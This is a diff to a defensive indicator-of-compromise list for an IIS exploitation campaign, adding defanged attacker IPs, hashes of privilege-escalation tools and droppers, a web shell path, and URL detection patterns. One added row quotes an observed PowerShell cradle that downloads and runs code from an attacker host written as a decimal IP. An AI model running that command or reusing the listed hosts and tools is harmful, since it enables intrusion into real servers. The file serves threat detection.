@@ -4,9 +4,9 @@ Indicators are defanged here (`[.]`, `hxxp`). The script uses the refanged value
 Random parts change on every host, so match on the fixed parts.
 
 Sources (links and how each was checked: [SOURCES.md](SOURCES.md)): **MS** = Microsoft MSRC,
-**FE** = Field Effect (updated 2026-12-10), **R7** = Rapid7 (2026-12-09, updated 2026-12-11), **H** = Huntress blog and
+**FE** = Field Effect (updated 2026-12-11), **R7** = Rapid7 (2026-12-09, updated 2026-12-11), **H** = Huntress blog and
 IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** = Arctic Wolf,
-**TS** = TrustedSec, **SO** = Sophos X-Ops IoC CSV (2026-12-10), **BD** = Bitdefender IoC CSV (2026-12-10). FE also cites Sophos, Blackpoint Cyber and other researchers.
+**TS** = TrustedSec, **SO** = Sophos X-Ops IoC CSV (2026-12-10), **BD** = Bitdefender IoC CSV (2026-12-10), **SR** = SOCRadar (staging-server write-up). FE also cites Sophos, Blackpoint Cyber and other researchers.
 
 ## Network
 
@@ -16,6 +16,9 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | 91.224.92[.]155, 211.167.49[.]15, 104.248.167[.]239, 64.227.29[.]56 | IP | Exploitation source IPs added in Rapid7's 2026-12-11 update | R7 |
 | 2.59.219[.]38, 23.95.190[.]126, 38.55.133[.]238, 38.60.235[.]144, 45.82.101[.]9, 46.36.35[.]71, 64.83.17[.]253, 64.120.92[.]37, 70.34.206[.]199, 84.32.70[.]155, 92.44.163[.]16, 103.142.212[.]35, 103.163.66[.]187, 117.238.234[.]161, 124.222.21[.]29, 130.12.182[.]25, 132.243.175[.]146, 140.235.39[.]236, 144.208.127[.]163, 146.70.147[.]23, 149.104.31[.]205, 149.104.83[.]63, 149.248.17[.]88, 151.243.18[.]14, 153.126.164[.]182, 162.35.108[.]23, 167.172.148[.]209, 177.231.251[.]14, 185.194.53[.]220, 198.104.107[.]142, 200.125.32[.]102, 206.238.180[.]72, 208.123.119[.]125 | IP | Payload and staging hosts that Sophos lists as "From Sophos telemetry" (downloads of `.exe`, `.dll`, `.ps1`, web shells, tunnelling tools after exploitation; ports vary) | SO |
 | 38.33.137[.]145, 38.33.137[.]163, 38.33.129[.]162, 38.33.135[.]99, 212.83.162[.]37, 104.223.123[.]137, 154.66.106[.]155, 91.92.43[.]233, 149.71.98[.]81, 177.72.161[.]228 | IP | Bitdefender telemetry: stager and beacon hosts (the `38.33.129[.]162` and `38.33.135[.]99` hosts also on SQL Servers without IIS), payload hosts for the `nvm.exe` dropper, the `file.exe` loader and `svchost.exe` implants, a scanner source and a hands-on follow-on source | BD |
+| 64[.]204[.]80[.]111, 144[.]76[.]60[.]58, 221[.]121[.]2[.]177, 94[.]183[.]156[.]20, 89[.]39[.]66[.]235, 81[.]22[.]193[.]248, 185[.]23[.]253[.]98, 217[.]138[.]201[.]140, 9[.]247[.]136[.]111, 45[.]61[.]129[.]114, 198[.]200[.]58[.]21, 158[.]247[.]202[.]78, 203[.]91[.]76[.]102, 183[.]82[.]123[.]79, 51[.]15[.]109[.]222, 8[.]221[.]108[.]61, 59[.]110[.]156[.]10, 204[.]12[.]163[.]85, 201[.]235[.]66[.]22, 111[.]124[.]198[.]113, 103[.]40[.]14[.]87, 171[.]232[.]252[.]238, 120[.]199[.]9[.]131, 110[.]42[.]32[.]117, 47[.]79[.]86[.]207, 111[.]170[.]153[.]149, 8[.]138[.]87[.]19, 43[.]226[.]58[.]240, 94[.]103[.]168[.]97, 222[.]138[.]96[.]137, 36[.]154[.]76[.]210, 31[.]24[.]80[.]50, 117[.]187[.]184[.]207, 116[.]62[.]4[.]149, 58[.]87[.]96[.]44, 114[.]66[.]36[.]40, 43[.]163[.]227[.]71, 152[.]233[.]30[.]18, 103[.]88[.]33[.]101, 185[.]229[.]190[.]98, 144[.]52[.]87[.]41, 82[.]156[.]215[.]91, 180[.]188[.]16[.]105, 51[.]75[.]116[.]50, 156[.]234[.]168[.]2, 144[.]52[.]87[.]11, 155[.]117[.]98[.]101, 104[.]233[.]151[.]35, 68[.]221[.]224[.]102, 198[.]38[.]83[.]6, 191[.]101[.]130[.]216, 102[.]220[.]160[.]82, 77[.]74[.]96[.]2, 146[.]4[.]7[.]30, 188[.]166[.]25[.]149, 136[.]244[.]112[.]248, 103[.]121[.]91[.]75, 149[.]104[.]78[.]225, 83[.]96[.]72[.]1, 188[.]190[.]31[.]57, 172[.]105[.]169[.]125, 196[.]206[.]225[.]68, 196[.]206[.]225[.]70, 185[.]211[.]100[.]226, 105[.]66[.]133[.]67, 42[.]61[.]41[.]5, 106[.]51[.]68[.]70, 72[.]2[.]1[.]24, 91[.]231[.]186[.]50, 159[.]65[.]135[.]219, 189[.]105[.]65[.]64, 210[.]1[.]226[.]5, 66[.]154[.]101[.]49, 47[.]243[.]64[.]18, 177[.]11[.]55[.]112, 38[.]98[.]2[.]33, 38[.]98[.]2[.]44, 67[.]205[.]0[.]146, 170[.]39[.]193[.]185, 176[.]52[.]129[.]69, 111[.]93[.]127[.]58, 120[.]29[.]5[.]1, 189[.]172[.]26[.]35, 181[.]193[.]33[.]234, 64[.]89[.]161[.]7 | IP | Sophos telemetry, rows the CSV gained after 2026-12-10: payload and staging hosts (downloads of `.exe`, `.ps1`, web shells, tunnelling tools; ports vary), read from the original CSV on 2026-12-11 | SO |
+| 198.211.100[.]122 (ports 80, 8000, 8080) | IP | Staging and payload server that SOCRadar examined (privilege-escalation tools, web shell dropper) | SR |
+| 3024601841 (decimal form of 180.71.194[.]241), port 1999, path `/c` | Command line | `iWR -USEb hxxp://3024601841:1999/c\|ieX` run through `cmd /c start /b powershell`; the dotted address does not match a search | FE (update 8) |
 | 23.166.88[.]6 | IP | Exploit source, in-process probe that adds an `X-Marker` response header (2026-12-09 08:56 UTC) | FE |
 | 38.33.137[.]165 (ports 21053, 30858) | IP | Cobalt Strike C2 / loader host | R7 |
 | 149.104.111[.]71 | IP | Variant D loader (`/x`, `/nw.exe`, `/hit`) | FE |
@@ -82,6 +85,20 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | 0c1abd84493b0f6b8599c643fdfa448c3f48b50035f2df16e09f4d1f803e39b7 | Ransomware detected as Mallox (`svchost.<5 random>.exe` in System32; sample not analyzed) | BD |
 | 56813d5b3e613d332cb471b1a777c111a87cb16bfa568a23b639f7bc16b17666 | `nvm.exe` dropper from 212.83.162[.]37 | BD |
 | bfb26c32a47b6ddd438b9073067353a3b7dc8083402e7cb5b2330ff89fde023d | `file.exe` shellcode loader from 104.223.123[.]137 | BD |
+| 614d9655e4b4b5378a071b05249325c0458f56c2619e591073320fbbe4570903 | Listed by Sophos telemetry without a file name | SO |
+| ff831846e0d711dd62e52d67d5c227eba485ce13a2ca2e7df43a1afc39830fee | Listed by Sophos telemetry without a file name | SO |
+| 283ef4e594e3734351c9a194282f0fde0d33f5858d6fb0c540c96a30fa61af9a | Listed by Sophos telemetry without a file name | SO |
+| 06976b61abf2984b2640788c1c97b719aa61cd9db54c8d483356d68d39c82511 | Listed by Sophos telemetry without a file name | SO |
+| 8e096c05848226d78dd348d8a8697ac424314fe5428233576eb0cd1a9cb87304 | Listed by Sophos telemetry without a file name | SO |
+| 02c0fd66befa3ef31122fa7dcecf43510c1f067e93e43a0427ef98a72bcdecb0 | `default_jsbg.ashx` encrypted web shell (hash computed by Field Effect from the Base64 in the command) | FE (update 8) |
+| 86c594cadd28bae02a1e24e70b1de54e0858cd0cdc6f54047fba80a5924ed60b | `EfsPotato.exe`, public tool or dropper found on the SOCRadar staging server | SR |
+| 8524fbc0d73e711e69d60c64f1f1b7bef35c986705880643dd4d5e17779e586d | `ps64.exe (PrintSpoofer x64)`, public tool or dropper found on the SOCRadar staging server | SR |
+| be02ad3f4d5a213a1e081ed5760cc0f062dc1cd60d259c45cde1b02f3d934bf4 | `psp2.bin (PrintSpoofer .NET port)`, public tool or dropper found on the SOCRadar staging server | SR |
+| 95b115038debcff42c6fe6cf1a89e4072b3e03f360ef62460cffcf7f5f4bdda7 | `pnp46.exe (PrintNotifyPotato)`, public tool or dropper found on the SOCRadar staging server | SR |
+| 162e733b7faacddeb01319ad7a35c05aca5954a2832e1b23aad39ec49f6138b2 | `i4610_pnp.dll / i4610_PNP360.dll (PNP360)`, public tool or dropper found on the SOCRadar staging server | SR |
+| 5291c6505d50e3d5797084929f250adddcc36f926bbe1bcf56af46c3bdae513c | `mrsx.exe (named pipe impersonation tool)`, public tool or dropper found on the SOCRadar staging server | SR |
+| 32265dba6092b3a07215cf747b4b74b5102c71121dbc517b536d1c8a2dc6e067 | `d.exe (named pipe impersonation tool)`, public tool or dropper found on the SOCRadar staging server | SR |
+| feddb10673b1a06b53de61fd871c66f13b199244ad3a58686a4d834674837838 | `payload.ps1 (web shell dropper)`, public tool or dropper found on the SOCRadar staging server | SR |
 | 0d3f761873a729132988c52770e8aa379724e582bf37fc917c07e05bed1a7fa3 | `tesst.json` miner config | H |
 | a07b4c8cb8c9703ea2a93e02f8e37c18b2c1ded8a01c35061abc8aafd6749636 | Listed in the Huntress CSV without a description | H |
 
@@ -89,6 +106,7 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 
 | Indicator | Context | Source |
 |---|---|---|
+| `C:\inetpub\wwwroot\default_jsbg.ashx` | Encrypted web shell; Field Effect saw the write attempted and could not establish that it was created (update 8) | FE |
 | `C:\ProgramData\winsvc.exe` | Variant E payload | FE |
 | Scheduled tasks `WinComponent`, `WinUpdate`, `WinWatchdog` | Variant E persistence | FE |
 | `WinComponent` value in HKLM/HKCU `...\CurrentVersion\Run` | Variant E persistence | FE |
@@ -146,6 +164,7 @@ IOC CSV (2026-12-10), **A** = Acronis TRU (2026-12-10), **K** = Kaseya, **AW** =
 | Requests for `default.aspx` under `WinSxS` | Public PoC | FE |
 | `...` (three or more dots) path segments; stems of 250+ characters; very long runs of one character | Exploit requests | FE, H |
 | `Shared Sub New`, `HttpContext.Current.Response`, `Sub R(__ctrl` in the URL (spaces may appear as `+`) | VB source smuggled in the path | H |
+| `#If+P=0`, `#Const+P=1` in the URL (Medium; one vendor) | Both December 9 exploit sources Field Effect compared sent these with `Shared+Sub+New` and `Sub+R(__ctrl)` | FE (update 8) |
 | Requests to `w<8 hex>.aspx`, `_vti_<6 hex>.aspx`, `svc_<6>.aspx` | Web shell use | FE, H, K |
 | Requests to `o_<6 chars>.txt` | Attacker reading command output back | FE, H |
 | `NemesIIS` in a user agent | Public PoC tools (attackers can change it) | TS |
